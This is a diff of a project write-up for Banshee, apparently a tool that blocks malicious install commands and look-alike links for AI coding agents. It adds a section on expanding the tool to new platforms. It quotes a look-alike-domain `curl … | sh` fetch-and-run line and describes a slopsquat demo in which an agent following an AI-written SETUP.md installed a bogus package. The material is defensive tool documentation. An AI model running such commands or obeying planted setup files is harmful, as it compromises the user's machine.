@@ -70,6 +70,14 @@ v0.3 takes the link judge back to agents: URLs in shell commands (`curl … | sh
 
 Then a real session: Kiro (`minimax-m2.5`) followed an AI-written `SETUP.md`, cloned from GitHub without a lookup, was blocked on `curl https://github-cli-releases.top/install.sh | sh`, read the official GitHub CLI page, and installed the release from `github.com` instead ([transcript](kiro-sessions/demo-installer-minimax-m2.5.jsonl)). [`eval/`](../eval/) measures it: 0 of 36 official install one-liners blocked, 22 of 23 look-alikes blocked.
 
-## 10. What we would do differently
+## 10. v0.4: the same loop, four more places
+
+The fourth spec, [`.kiro/specs/banshee-everywhere/`](../.kiro/specs/banshee-everywhere/), takes the engine to Claude Code and Cursor, pull requests (a GitHub Action), registries (a hash-only pre-claim feed) and phones (a share target), and adds an opt-in list of reported phishing next to the name check instead of pretending to replace blocklists.
+
+- **Review first, again by the custom agent.** `goldfish-critic` returned 9 findings, 3 blocking ([report](egm/everywhere-critic.md), [resolutions](egm/everywhere-resolution.md)): a pull request could switch off its own check by shipping an ignore file; the Action would have failed Banshee's own PRs because the repo is full of deliberate bad examples; a reported page on a big platform could have blocked the whole platform; the share target would have sent shared text messages to the server. All fixed in design revision 2 before code.
+- **Two Kiro sessions in parallel** with disjoint file ownership written into the design: session A built the known-bad layer (core and extension) and the pre-claim feed, session B the Claude Code and Cursor hook formats and `banshee ci` with the Action (logs: `docs/kiro-sessions/everywhere-A.log`, `everywhere-B.log`). The suite grew from 530 to 623 tests.
+- **Counterfactual in a real session.** `demo/without-banshee/` runs Kiro on an AI-written `SETUP.md` against a local one-package registry whose `react-codeshift` only prints what a slopsquat could do: without the hook Kiro installed and ran it; with the hook it was blocked and Kiro switched to `jscodeshift` (transcripts in `docs/kiro-sessions/`).
+
+## 11. What we would do differently
 
 Kiro Web runs PreToolUse hooks too, but we only tested the IDE-compatible hook format through Kiro CLI. A PATH shim would catch installs hidden inside scripts, which the command parser cannot see. For v0.2 we did not rerun the Goldfish reviews on the links design; for v0.3 we did, with a Kiro custom agent, and it paid for itself in the first run. Running the same custom agent on the v0.2 links design is the first thing to do before a Chrome Web Store release.
